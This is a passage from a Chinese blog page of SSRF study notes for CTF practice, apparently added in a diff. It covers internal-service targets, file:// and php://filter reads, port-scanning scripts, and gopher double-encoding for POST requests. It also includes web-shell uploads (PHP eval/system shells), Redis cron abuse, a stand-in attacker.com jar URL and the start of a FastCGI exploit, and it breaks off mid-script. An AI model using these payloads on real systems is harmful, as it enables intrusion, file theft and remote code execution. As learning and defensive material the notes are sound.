@@ -1,0 +1,2203 @@
+
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="utf-8" />
+    <title>SSRF 服务端请求伪造 | lgb的小站</title>
+    <meta name="author" content="lgb" />
+    <meta name="description" content="当我猜到谜底，才发现 一切都已过去，岁月已换了谜底 ——席慕容《谜题》" />
+    <meta name="keywords" content="" />
+    <meta
+        name="viewport"
+        content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0"
+    />
+    <link rel="icon" href="/images/avatar.jpg" />
+    <link rel="preconnect" href="https://s4.zstatic.net" />
+<script src="https://s4.zstatic.net/ajax/libs/vue/3.3.7/vue.global.prod.min.js"></script>
+<link rel="stylesheet" href="https://s4.zstatic.net/ajax/libs/font-awesome/6.4.2/css/all.min.css" />
+<link rel="preconnect" href="https://fonts.googleapis.cn" />
+<link rel="preconnect" href="https://fonts.gstatic.cn" crossorigin />
+<link
+    rel="stylesheet"
+    href="https://fonts.googleapis.cn/css2?family=Fira+Code:wght@400;500;600;700&family=Lexend:wght@400;500;600;700;800;900&family=Noto+Sans+SC:wght@400;500;600;700;800;900&display=swap"
+/>
+<script> const mixins = {}; </script>
+
+<script src="https://polyfill.alicdn.com/v3/polyfill.min.js?features=default"></script>
+
+
+<script src="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://s4.zstatic.net/ajax/libs/highlightjs-line-numbers.js/2.8.0/highlightjs-line-numbers.min.js"></script>
+<link
+    rel="stylesheet"
+    href="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/styles/github.min.css"
+/>
+<script src="/js/lib/highlight.js"></script>
+
+
+
+<script src="/js/lib/preview.js"></script>
+
+
+
+
+
+
+
+
+
+<link rel="stylesheet" href="/css/main.css" />
+<link rel="stylesheet" href="/css/boards.css" />
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body>
+    <div id="layout">
+        <transition name="fade">
+            <div id="loading" v-show="loading">
+                <div id="loading-circle">
+                    <h2>LOADING</h2>
+                    <p>加载过慢请开启缓存 浏览器默认开启</p>
+                    <img src="/images/loading.gif" />
+                </div>
+            </div>
+        </transition>
+        <div id="menu" :class="{ hidden: hiddenMenu, 'menu-color': menuColor}">
+    <nav id="desktop-menu">
+        <a class="title" href="/">
+            <span>LGB的小站</span>
+        </a>
+        
+        <a href="/">
+            <i class="fa-solid fa-house fa-fw"></i>
+            <span>&ensp;Home</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/about">
+            <i class="fa-solid fa-id-card fa-fw"></i>
+            <span>&ensp;About</span>
+        </a>
+        
+        <a href="/archives">
+            <i class="fa-solid fa-box-archive fa-fw"></i>
+            <span>&ensp;Archives</span>
+        </a>
+        
+        <a href="/categories">
+            <i class="fa-solid fa-bookmark fa-fw"></i>
+            <span>&ensp;Categories</span>
+        </a>
+        
+        <a href="/tags">
+            <i class="fa-solid fa-tags fa-fw"></i>
+            <span>&ensp;Tags</span>
+        </a>
+        
+        <a href="/links">
+            <i class="fa-solid fa-link fa-fw"></i>
+            <span>&ensp;Links</span>
+        </a>
+        
+        <a href="/game">
+            <i class="fa-solid fa-gamepad fa-fw"></i>
+            <span>&ensp;Game</span>
+        </a>
+        
+    </nav>
+    <nav id="mobile-menu">
+        <div class="title" @click="showMenuItems = !showMenuItems">
+            <i class="fa-solid fa-bars fa-fw"></i>
+            <span>&emsp;LGB的小站</span>
+        </div>
+        <transition name="slide">
+            <div class="items" v-show="showMenuItems">
+                
+                <a href="/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-house fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Home</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/about">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-id-card fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">About</div>
+                    </div>
+                </a>
+                
+                <a href="/archives">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-box-archive fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Archives</div>
+                    </div>
+                </a>
+                
+                <a href="/categories">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-bookmark fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Categories</div>
+                    </div>
+                </a>
+                
+                <a href="/tags">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-tags fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Tags</div>
+                    </div>
+                </a>
+                
+                <a href="/links">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-link fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Links</div>
+                    </div>
+                </a>
+                
+                <a href="/game">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-gamepad fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Game</div>
+                    </div>
+                </a>
+                
+            </div>
+        </transition>
+    </nav>
+</div>
+<transition name="fade">
+    <div id="menu-curtain" @click="showMenuItems = !showMenuItems" v-show="showMenuItems"></div>
+</transition>
+
+        <div id="main" :class="loading ? 'into-enter-from': 'into-enter-active'">
+<div class="article">
+<div class="board-detail" v-pre>
+    <div class="board-crumb"><a href="/">Home</a> &nbsp;/&nbsp; <a href="/notes/">板块</a> &nbsp;/&nbsp; <span>SSRF 服务端请求伪造</span></div>
+    <h1 class="board-h1">SSRF 服务端请求伪造</h1>
+    <div class="board-meta">Server-Side Request Forgery &nbsp;·&nbsp; 2 篇资料 &nbsp;·&nbsp; 10 个主题</div>
+    <p class="board-intro">从内网访问、伪协议读文件、端口扫描，到 gopher POST 二次编码与文件上传；再往上是 DNS 重绑定、云元数据和 Redis / FastCGI / MySQL 内网服务攻击。</p>
+    <div class="board-topics">
+        <span class="board-chip">常见触发点</span>
+        <span class="board-chip">file / dict / gopher 协议</span>
+        <span class="board-chip">PHP filter 读源码</span>
+        <span class="board-chip">端口扫描与超时判断</span>
+        <span class="board-chip">gopher POST 二次 URL 编码</span>
+        <span class="board-chip">CRLF 走私</span>
+        <span class="board-chip">IP / URL 变体绕过</span>
+        <span class="board-chip">DNS Rebinding / 302 绕过</span>
+        <span class="board-chip">云元数据与 IMDSv2</span>
+        <span class="board-chip">Redis / FastCGI / MySQL</span>
+        <span class="board-chip tool">gopher_POST.py</span>
+        <span class="board-chip tool">gopher_upload.py</span>
+        <span class="board-chip tool">scan_ssrf.py</span>
+        <span class="board-chip tool">扫描端口.py</span>
+    </div>
+    <div class="board-toc"><h3>本板块目录</h3><ul>
+        <li><a href="#src-0">SSRF 从入门到精通</a> <span class="board-count">概述、内网访问、伪协议、端口扫描、POST、上传文件、实战与题目</span></li>
+        <li><a href="#src-1">SSRF 知识总结与绕过体系</a> <span class="board-count">触发点、协议、绕过、云环境、内网服务攻击、防御</span></li>
+    </ul></div>
+    <div class="board-sources">
+        <section id="src-0">
+            <h2 class="board-src-title">SSRF 从入门到精通</h2>
+            <p class="board-src-note">概述、内网访问、伪协议、端口扫描、POST、上传文件、实战与题目</p>
+            <div class="content md-body">
+<h1>SSRF（服务器端请求伪造）从入门到精通</h1>
+<hr />
+<h2>一、概述</h2>
+<p>SSRF 是攻击者让服务端发起非预期的请求，从而访问内网资源或绕过防火墙。</p>
+<p><strong>漏洞成因</strong>：服务端对用户传入的 URL/地址缺乏校验，直接发起请求。</p>
+<p><strong>核心特征</strong>：让服务器替你发请求，以服务器的身份（内网权限）访问本来访问不到的资源。</p>
+<hr />
+<h2>二、内网访问</h2>
+<h3>2.1 内网常见攻击目标</h3>
+<table>
+<thead>
+<tr>
+<th>服务</th>
+<th>端口</th>
+<th>攻击方式</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Redis</td>
+<td>6379</td>
+<td>写计划任务/SSH key/Webshell</td>
+</tr>
+<tr>
+<td>MySQL</td>
+<td>3306</td>
+<td>文件读（LOAD_FILE）/ UDF 提权</td>
+</tr>
+<tr>
+<td>FastCGI</td>
+<td>9000</td>
+<td>PHP 代码注入</td>
+</tr>
+<tr>
+<td>Memcached</td>
+<td>11211</td>
+<td>敏感信息泄漏</td>
+</tr>
+<tr>
+<td>Docker API</td>
+<td>2375/2376</td>
+<td>未授权创建容器，挂载宿主机逃逸</td>
+</tr>
+<tr>
+<td>Kubelet</td>
+<td>10250</td>
+<td>Pod 列表/命令执行</td>
+</tr>
+<tr>
+<td>Elasticsearch</td>
+<td>9200</td>
+<td>数据查询</td>
+</tr>
+<tr>
+<td>MongoDB</td>
+<td>27017</td>
+<td>未授权读写</td>
+</tr>
+<tr>
+<td>Jenkins</td>
+<td>8080</td>
+<td>Script Console RCE</td>
+</tr>
+<tr>
+<td>Zabbix</td>
+<td>10050/10051</td>
+<td>信息泄漏</td>
+</tr>
+<tr>
+<td>Hadoop YARN</td>
+<td>8088</td>
+<td>提交 App RCE</td>
+</tr>
+<tr>
+<td>ActiveMQ</td>
+<td>8161</td>
+<td>反序列化 RCE</td>
+</tr>
+<tr>
+<td>PostgreSQL</td>
+<td>5432</td>
+<td>读文件 / RCE</td>
+</tr>
+<tr>
+<td>CouchDB</td>
+<td>5984</td>
+<td>未授权 RCE</td>
+</tr>
+</tbody>
+</table>
+<h3>2.2 实战：内网访问</h3>
+<p>题目要求访问 <code>127.0.0.1/flag.php</code>，后端用 PHP cURL 实现，简单直接：</p>
+<pre><code>?url=http://127.0.0.1/flag.php
+</code></pre>
+<p>页面加载成功即可看到 flag。这是最基础的 SSRF，后端无任何过滤。</p>
+<p><strong>关键点</strong>：你直接访问不到内网的 127.0.0.1，但目标服务器自己是可以访问自己的 127.0.0.1 的。SSRF 就是让服务器代你访问。</p>
+<hr />
+<h2>三、伪协议读取文件</h2>
+<h3>3.1 各语言/框架支持的协议</h3>
+<table>
+<thead>
+<tr>
+<th>函数/框架</th>
+<th>可用协议</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>PHP <code>file_get_contents()</code></td>
+<td><code>file://</code>, <code>php://filter</code>, <code>http://</code>, <code>ftp://</code>, <code>data://</code>, <code>phar://</code></td>
+</tr>
+<tr>
+<td>PHP <code>curl_exec()</code></td>
+<td><code>file://</code>, <code>dict://</code>, <code>gopher://</code>, <code>ftp://</code>, <code>tftp://</code>, <code>telnet://</code>, <code>ldap://</code></td>
+</tr>
+<tr>
+<td>PHP <code>fopen()</code></td>
+<td><code>file://</code>, <code>php://filter</code></td>
+</tr>
+<tr>
+<td>Java <code>URLConnection</code></td>
+<td><code>file://</code>, <code>netdoc://</code>, <code>jar://</code>, <code>ftp://</code></td>
+</tr>
+<tr>
+<td>Java <code>Request.Get()</code></td>
+<td><code>file://</code></td>
+</tr>
+<tr>
+<td>Python <code>urllib</code></td>
+<td><code>file://</code>, <code>http://</code>, <code>ftp://</code>, <code>data://</code></td>
+</tr>
+<tr>
+<td>Python <code>requests</code></td>
+<td><code>http://</code> <code>https://</code>（需要底层 hook）</td>
+</tr>
+<tr>
+<td>Node.js <code>http.get()</code></td>
+<td><code>http://</code>, <code>https://</code></td>
+</tr>
+<tr>
+<td>Node.js <code>request</code></td>
+<td><code>http://</code>, <code>https://</code>, <code>file://</code></td>
+</tr>
+<tr>
+<td>cURL</td>
+<td><code>file://</code>, <code>dict://</code>, <code>gopher://</code>, <code>ftp://</code>, <code>tftp://</code>, <code>telnet://</code>, <code>ldap://</code>, <code>smb://</code></td>
+</tr>
+</tbody>
+</table>
+<h3>3.2 常用读取方式</h3>
+<pre><code class="language-bash"># file 协议读文件
+file:///etc/passwd
+file:///flag
+file:///proc/1/environ       # 环境变量
+file:///proc/1/cmdline       # 启动命令
+file:///proc/net/tcp         # 网络连接
+file:///proc/self/fd/1       # 进程文件描述符
+
+# PHP filter 读源码（避免执行 PHP）
+php://filter/convert.base64-encode/resource=/var/www/html/index.php
+php://filter/read=convert.base64-encode/resource=flag.php
+php://filter/string.rot13/resource=/etc/passwd
+
+# Java 特有
+netdoc:///etc/passwd
+jar:http://attacker.com/evil.jar!/com/evil.class
+
+# data 协议
+data://text/plain;base64,PD9waHAgcGhwaW5mbygpOyA/Pg==
+</code></pre>
+<h3>3.3 CTF 题目示例</h3>
+<p><strong>示例1：PHP file_get_contents SSRF 读源码</strong></p>
+<pre><code class="language-php">// challenge.php?url=php://filter/convert.base64-encode/resource=flag.php
+$url = $_GET['url'];
+echo file_get_contents($url);
+// 返回 base64 编码的 flag.php 源码，解码即可
+</code></pre>
+<p><strong>示例2：Java 应用读文件</strong></p>
+<pre><code>// Java SSRF，file:// 被过滤后用 netdoc:// 绕过
+?url=netdoc:///flag
+</code></pre>
+<h3>3.4 实战：伪协议读取文件</h3>
+<p>题目要求读取 Web 目录下的 <code>flag.php</code>。直接访问 <code>127.0.0.1/flag.php</code> 会执行 PHP 代码看不到源码，需要用 <code>file://</code> 协议：</p>
+<pre><code>?url=file:///var/www/html/flag.php
+</code></pre>
+<p>访问成功后页面只显示 <code>???</code> 或空白，因为 PHP 代码不会在浏览器渲染。<strong>右键查看网页源码</strong>就能看到 flag。</p>
+<hr />
+<h2>四、端口扫描</h2>
+<h3>4.1 方法对比</h3>
+<table>
+<thead>
+<tr>
+<th>方法</th>
+<th>优点</th>
+<th>缺点</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>HTTP 响应差异</td>
+<td>简单直接</td>
+<td>容易被 WAF 检测</td>
+</tr>
+<tr>
+<td>超时判断</td>
+<td>通用性强</td>
+<td>不精确</td>
+</tr>
+<tr>
+<td>dict 协议</td>
+<td>能获取 banner 信息</td>
+<td>需要目标支持 dict</td>
+</tr>
+<tr>
+<td>gopher 协议</td>
+<td>灵活，可构造任意包</td>
+<td>需要手动构造</td>
+</tr>
+<tr>
+<td>ftp 协议</td>
+<td>能获取 FTP banner</td>
+<td>仅限 FTP 端口</td>
+</tr>
+</tbody>
+</table>
+<h3>4.2 dict 协议扫描</h3>
+<pre><code class="language-bash"># 逐个端口探测，根据响应判断是否开放
+dict://127.0.0.1:6379      # 返回 Redis 信息 = 开放
+dict://127.0.0.1:3306      # 返回 MySQL 版本 = 开放
+dict://127.0.0.1:22        # 无响应/报错 = 未开放或不是明文协议
+</code></pre>
+<h3>4.3 HTTP 超时判断</h3>
+<pre><code class="language-python"># Blast 思路：对内网 IP 遍历端口
+# 请求 http://10.0.0.1:6379/
+# 瞬间返回 Connection Refused = 未开放
+# 长时间挂起 = 开放（非 HTTP 端口，等待超时）
+# 快速返回正常页面 = HTTP 服务开放
+import requests
+
+for port in [22, 80, 443, 3306, 6379, 8080, 9000, 11211, 27017]:
+    try:
+        r = requests.get(f&quot;http://target/ssrf?url=http://127.0.0.1:{port}/&quot;, timeout=3)
+    except requests.Timeout:
+        print(f&quot;Port {port}: OPEN (timeout - non-HTTP service)&quot;)
+    except requests.ConnectionError:
+        print(f&quot;Port {port}: CLOSED&quot;)
+    else:
+        print(f&quot;Port {port}: OPEN (HTTP service, len={len(r.text)})&quot;)
+</code></pre>
+<h3>4.4 CTF 题目示例</h3>
+<p><strong>示例：HITCON CTF 2017 — 内网探测+Redis getshell</strong></p>
+<pre><code>先 dict://127.0.0.1:6379 发现 Redis 开放且未授权
+再用 gopher 写 cron 计划任务反弹 shell
+</code></pre>
+<h3>4.5 实战：端口扫描（Burp Suite Intruder）</h3>
+<p>题目提示端口范围是 <code>8000-9000</code>，用 Burp Suite Intruder 爆破：</p>
+<ol>
+<li>抓包，设置 URL 参数为变量：
+   <code>?url=http://127.0.0.1:8000/flag.php
+                              ^^^^  → 设为变量位置 $</code></li>
+<li>Payload type 选择 <strong>Numbers</strong>，范围 <code>8000-9000</code>，步进 1</li>
+<li>线程数建议 <strong>4 个</strong>，不要太多否则触发限速</li>
+<li>爆破结果：<strong>8723</strong> 端口返回长度不同（开放端口）</li>
+</ol>
+<p>最终 payload：</p>
+<pre><code>?url=http://127.0.0.1:8723/flag.php
+</code></pre>
+<hr />
+<h2>五、POST 请求</h2>
+<h3>5.1 gopher 协议发 POST</h3>
+<p>gopher 协议可以构造任意 TCP 数据包，包括完整的 HTTP POST 请求：</p>
+<pre><code class="language-python">import urllib.parse
+
+# 构造 POST 请求（向 127.0.0.1:8080/admin 发 POST）
+payload = &quot;&quot;&quot;POST /admin HTTP/1.1
+Host: 127.0.0.1:8080
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 9
+
+user=admin&quot;&quot;&quot;
+
+gopher_url = &quot;gopher://127.0.0.1:8080/_&quot; + urllib.parse.quote(payload)
+print(gopher_url)
+</code></pre>
+<p>关键点：
+- URL 编码时 <code>_</code> 后的所有内容都会被编码
+- <code>%0d%0a</code> 代表 <code>\r\n</code>（HTTP 换行）
+- <code>%0d%0a%0d%0a</code> 代表 Header 结束，Body 开始
+- Content-Length 必须精确</p>
+<h3>5.2 CRLF 注入发 POST（URL 中嵌入换行）</h3>
+<p>部分后端（如某些 Java 版本）会将 URL 中的 <code>%0d%0a</code> 解析为换行，从而注入 Header 和 Body：</p>
+<pre><code>http://127.0.0.1/admin%20HTTP/1.1%0d%0a
+Host:%20127.0.0.1%0d%0a
+Content-Type:%20application/x-www-form-urlencoded%0d%0a
+Content-Length:%209%0d%0a
+%0d%0a
+user=admin
+</code></pre>
+<p>实际请求会变成：</p>
+<pre><code>GET /admin HTTP/1.1
+Host: 127.0.0.1       ← 攻击者注入的
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 9
+
+user=admin
+</code></pre>
+<h3>5.3 Gopher 协议 POST 核心：<strong>二次 URL 编码</strong></h3>
+<p>这是用 gopher 发 POST 最重要的技巧。</p>
+<p><strong>为什么要两次编码？</strong></p>
+<ol>
+<li><strong>第一次 URL 编码</strong>：将 HTTP 请求包中的特殊字符（换行符 <code>\r\n</code> → <code>%0d%0a</code>、空格等）进行编码，形成 gopher 协议数据部分</li>
+<li><strong>第二次 URL 编码</strong>：你通过浏览器/URL 参数传入时，<code>?url=gopher://...</code> 的整个值会被浏览器自动做一次 URL 解码，服务端拿到后再做一次。所以需要在发送前把<strong>所有 <code>%</code> 再编码一次</strong>（<code>%</code> → <code>%25</code>），这样经过两次解码后，gopher 数据就是正确的原始格式。</li>
+</ol>
+<pre><code>原始 POST 包
+  → 第一次编码（%0d%0a 替换换行等）
+  → 第二次编码（% → %25，保护第一次编码结果）
+  → 发送给 SSRF 点
+  → 浏览器自动解码一次
+  → 服务端 cURL 解码一次
+  → 还原为原始 POST 包
+</code></pre>
+<p><strong>手动编码步骤</strong>：</p>
+<p>步骤一：构造原始 POST 请求包：</p>
+<pre><code>POST /flag.php HTTP/1.1
+Host: 127.0.0.1:80
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 36
+
+key=a23efde9fbddeb0cd5755d9a532c9342
+</code></pre>
+<p>步骤二：第一次 URL 编码（将所有换行 <code>\r\n</code> 替换为 <code>%0d%0a</code>，空格替换为 <code>%20</code>）：</p>
+<pre><code>POST%20/flag.php%20HTTP/1.1%0d%0aHost:%20127.0.0.1:80%0d%0aContent-Type:%20application/x-www-form-urlencoded%0d%0aContent-Length:%2036%0d%0a%0d%0akey=a23efde9fbddeb0cd5755d9a532c9342
+</code></pre>
+<p>步骤三：将上面结果中的 <code>%0A</code> 全部替换为 <code>%0D%0A</code>（某些后端严格要求 <code>\r\n</code> 必须完整），然后进行第二次 URL 编码（把 <code>%</code> 变成 <code>%25</code>）：</p>
+<pre><code>%25%50%25%4F%25%53%25%54%25%32%25%30%25%32%25%46%25%36%25%36...
+</code></pre>
+<p>步骤四：拼接到 gopher URL：</p>
+<pre><code>gopher://127.0.0.1:80/_&lt;第二次编码后的数据&gt;
+</code></pre>
+<p><strong>Python 一键编码</strong>：</p>
+<pre><code class="language-python">import urllib.parse
+
+# 1. 原始 POST 请求
+post_raw = &quot;&quot;&quot;POST /flag.php HTTP/1.1
+Host: 127.0.0.1:80
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 36
+
+key=a23efde9fbddeb0cd5755d9a532c9342&quot;&quot;&quot;
+
+# 2. 第一次编码
+first_encode = urllib.parse.quote(post_raw, safe='')
+# 3. 将 %0A 替换为 %0D%0A (确保 \r\n 完整)
+first_encode = first_encode.replace('%0A', '%0D%0A')
+# 4. 第二次编码
+second_encode = urllib.parse.quote(first_encode, safe='')
+
+# 5. 最终 payload
+payload = f&quot;gopher://127.0.0.1:80/_{second_encode}&quot;
+print(payload)
+</code></pre>
+<h3>5.4 实战：POST 请求</h3>
+<p><strong>题目描述</strong>：SSRF 用 PHP cURL 实现，且会跟踪 302 跳转。目标是向 <code>127.0.0.1/flag.php</code> 发 POST 请求。</p>
+<p><strong>步骤1</strong>：先访问 <code>http://127.0.0.1/flag.php</code> 看到输入框，查看源码获得 key：</p>
+<pre><code>key = a23efde9fbddeb0cd5755d9a532c9342  （每个人的 key 不同）
+</code></pre>
+<p><strong>步骤2</strong>：用 <code>file://</code> 协议读取 index.php 和 flag.php 源码，了解后端逻辑：</p>
+<pre><code>?url=file:///var/www/html/index.php
+?url=file:///var/www/html/flag.php
+</code></pre>
+<p><strong>步骤3</strong>：构造 gopher POST 请求（<strong>关键：需要二次 URL 编码</strong>），将 key 作为 POST 参数发送：</p>
+<pre><code>POST /flag.php HTTP/1.1
+Host: 127.0.0.1:80
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 36
+
+key=a23efde9fbddeb0cd5755d9a532c9342
+</code></pre>
+<p><strong>步骤4</strong>：用上面的 Python 脚本生成最终 payload，通过 <code>?url=</code> 传入。注意：
+- GET 请求可以不要 <code>Host</code> 头，但 <strong>POST 请求必须有 Host 头</strong>
+- <code>Content-Length</code> 必须精确计算
+- 最终 body 末尾需要有 <code>%0d%0a</code> 表示结束</p>
+<p><strong>最终 payload 示例</strong>：</p>
+<pre><code>?url=gopher://127.0.0.1:80/_%25%35%30%25%34%66...
+</code></pre>
+<h3>5.5 CTF 题目示例</h3>
+<p><strong>示例：GXYCTF 2019 — gopher POST 请求 getshell</strong></p>
+<pre><code>目标 SSRF 点不支持 file:// 读文件，但支持 gopher
+内网 127.0.0.1:80/admin.php 可以执行命令但需要 POST
+用 gopher 构造 POST 请求 POST /admin.php body=cmd=cat /flag
+</code></pre>
+<hr />
+<h2>六、上传文件</h2>
+<h3>6.1 gopher 构造文件上传</h3>
+<pre><code class="language-python">import urllib.parse
+# 导入 URL 编码模块
+# 后面会把 HTTP 请求内容编码成 gopher URL 能携带的格式
+
+
+# 构造一个 multipart/form-data 文件上传请求体
+body = &quot;&quot;&quot;------WebKitFormBoundaryx3jf2k
+Content-Disposition: form-data; name=&quot;file&quot;; filename=&quot;shell.php&quot;
+Content-Type: application/octet-stream
+
+&lt;?php system($_GET['cmd']); ?&gt;
+------WebKitFormBoundaryx3jf2k
+Content-Disposition: form-data; name=&quot;submit&quot;
+
+upload
+------WebKitFormBoundaryx3jf2k--&quot;&quot;&quot;
+
+# body 模拟浏览器上传文件时发送的数据
+#
+# multipart/form-data 格式：
+#
+# ------boundary
+# 文件字段信息
+# 文件内容
+#
+# ------boundary
+# 普通表单字段
+#
+# ------boundary--
+#
+# 这里模拟上传：
+# 文件名：shell.php
+# 内容：PHP代码
+
+
+# 构造完整 HTTP 请求
+payload = f&quot;&quot;&quot;POST /upload.php HTTP/1.1
+Host: 127.0.0.1
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryx3jf2k
+Content-Length: {len(body)}
+
+{body}&quot;&quot;&quot;
+
+
+# payload 是一整个 HTTP 请求字符串
+#
+# 等价于浏览器发送：
+#
+# POST /upload.php HTTP/1.1
+# Host: 127.0.0.1
+#
+# 请求头
+#
+# 空行
+#
+# multipart 请求体
+
+
+# 构造 gopher URL
+gopher_url = &quot;gopher://127.0.0.1:80/_&quot; + urllib.parse.quote(payload)
+
+
+# gopher 协议：
+# 可以让支持 SSRF 的服务器向指定 TCP 服务发送自定义数据
+#
+# 格式：
+#
+# gopher://目标IP:端口/_发送的数据
+#
+#
+# urllib.parse.quote()
+# 对 HTTP 请求进行 URL 编码
+#
+# 因为 HTTP 请求中包含：
+# 空格
+# 换行
+# 特殊符号
+#
+# 需要转换成 URL 安全格式
+#
+# 例如：
+#
+# 空格 -&gt; %20
+# 换行 -&gt; %0A
+# /    -&gt; %2F
+#
+#
+# 最终生成：
+#
+# gopher://127.0.0.1:80/_POST%20/upload.php...
+</code></pre>
+<h3>6.3 实战：上传文件</h3>
+<p><strong>步骤1</strong>：访问 <code>127.0.0.1/flag.php</code>，发现上传表单<strong>没有 submit 按钮</strong>。查看源码发现 <code>&lt;form&gt;</code> 标签不完整。</p>
+<p><strong>步骤2</strong>：在浏览器 F12 中手动给 <code>&lt;form&gt;</code> 标签内加上 <code>submit</code>，或者直接用 Burp 抓包构造上传请求。</p>
+<p><strong>步骤3</strong>：在正常上传页面（外网）随便上传一个文件，用 Burp 抓包获取 multipart/form-data 格式模板。</p>
+<p><strong>步骤4</strong>：构造上传 POST 包，改成要上传的恶意文件：</p>
+<pre><code>POST /flag.php HTTP/1.1
+Host: 127.0.0.1:80
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryx3jf2k
+Content-Length: 342
+
+------WebKitFormBoundaryx3jf2k
+Content-Disposition: form-data; name=&quot;file&quot;; filename=&quot;shell.php&quot;
+Content-Type: application/octet-stream
+
+&lt;?php eval($_REQUEST[&quot;cmd&quot;]);?&gt;
+------WebKitFormBoundaryx3jf2k
+Content-Disposition: form-data; name=&quot;submit&quot;
+
+上传
+------WebKitFormBoundaryx3jf2k--
+</code></pre>
+<p><strong>步骤5</strong>：用 Python 脚本二次编码（同 POST 请求那一节），生成 gopher URL：</p>
+<pre><code class="language-python">import urllib.parse
+
+upload_raw = &quot;&quot;&quot;POST /flag.php HTTP/1.1
+Host: 127.0.0.1:80
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryx3jf2k
+Content-Length: 342
+
+------WebKitFormBoundaryx3jf2k
+Content-Disposition: form-data; name=&quot;file&quot;; filename=&quot;shell.php&quot;
+Content-Type: application/octet-stream
+
+&lt;?php eval($_REQUEST[&quot;cmd&quot;]);?&gt;
+------WebKitFormBoundaryx3jf2k
+Content-Disposition: form-data; name=&quot;submit&quot;
+
+上传
+------WebKitFormBoundaryx3jf2k--&quot;&quot;&quot;
+
+# 第一次编码
+first = urllib.parse.quote(upload_raw, safe='')
+first = first.replace('%0A', '%0D%0A')
+# 第二次编码
+second = urllib.parse.quote(first, safe='')
+
+payload = f&quot;gopher://127.0.0.1:80/_{second}&quot;
+print(payload)
+</code></pre>
+<p><strong>步骤6</strong>：通过 SSRF 发送 payload。虽然可能返回 504 Gateway Timeout 或卡住，但文件已经上传成功。</p>
+<p><strong>踩坑记录</strong>：
+- <strong>文本格式一定要对</strong>：Windows 的 <code>\r\n</code> 和 Linux 的 <code>\n</code> 编码结果不同，可能导致目标无法解析。建议在 Python 脚本中用三引号字符串保证换行符格式正确
+- <code>Content-Length</code> 必须计算准确，包括 boundary 和每行的 <code>\r\n</code>
+- 如果脚本生成的编码一直不对，可以尝试手动用在线 URL 编码工具一步步操作</p>
+<h3>6.4 之前的 CTF 题目示例</h3>
+<p><strong>示例：利用 Redis 写 Webshell + SSRF 上传</strong></p>
+<pre><code>场景：内网 6379 Redis 未授权 + 80 Web 目录可写
+1. gopher://127.0.0.1:6379/_...CONFIG SET dir /var/www/html...
+2. 写入 shell.php
+3. 通过 SSRF HTTP 访问 http://127.0.0.1/shell.php?cmd=cat /flag*
+</code></pre>
+<hr />
+<h2>七、FastCGI 协议</h2>
+<h3>7.1 原理</h3>
+<p>PHP-FPM 默认监听 9000 端口，使用 FastCGI 协议通信。攻击者通过 SSRF 直接发送 FastCGI 数据包，利用 <code>PHP_VALUE</code> 参数动态修改 PHP 配置，加载恶意代码。</p>
+<h3>7.2 利用条件</h3>
+<ol>
+<li>目标开启 PHP-FPM（默认端口 9000）</li>
+<li>PHP-FPM 监听在可访问的地址（127.0.0.1 或内网）</li>
+<li>PHP 版本 &gt;= 5.3.3 可利用 <code>auto_prepend_file</code></li>
+<li>存在一个已存在的 PHP 文件让 FPM 去执行</li>
+</ol>
+<h3>7.3 利用方式1：auto_prepend_file + php://input</h3>
+<pre><code class="language-python">import urllib.parse
+import socket
+import struct
+
+# FastCGI 协议构造（简化版）
+fcgi_request = b&quot;&quot;
+# FCGI_VERSION_1
+fcgi_request += b&quot;\x01&quot;
+# FCGI_BEGIN_REQUEST
+fcgi_request += b&quot;\x01&quot;
+# Request ID = 1
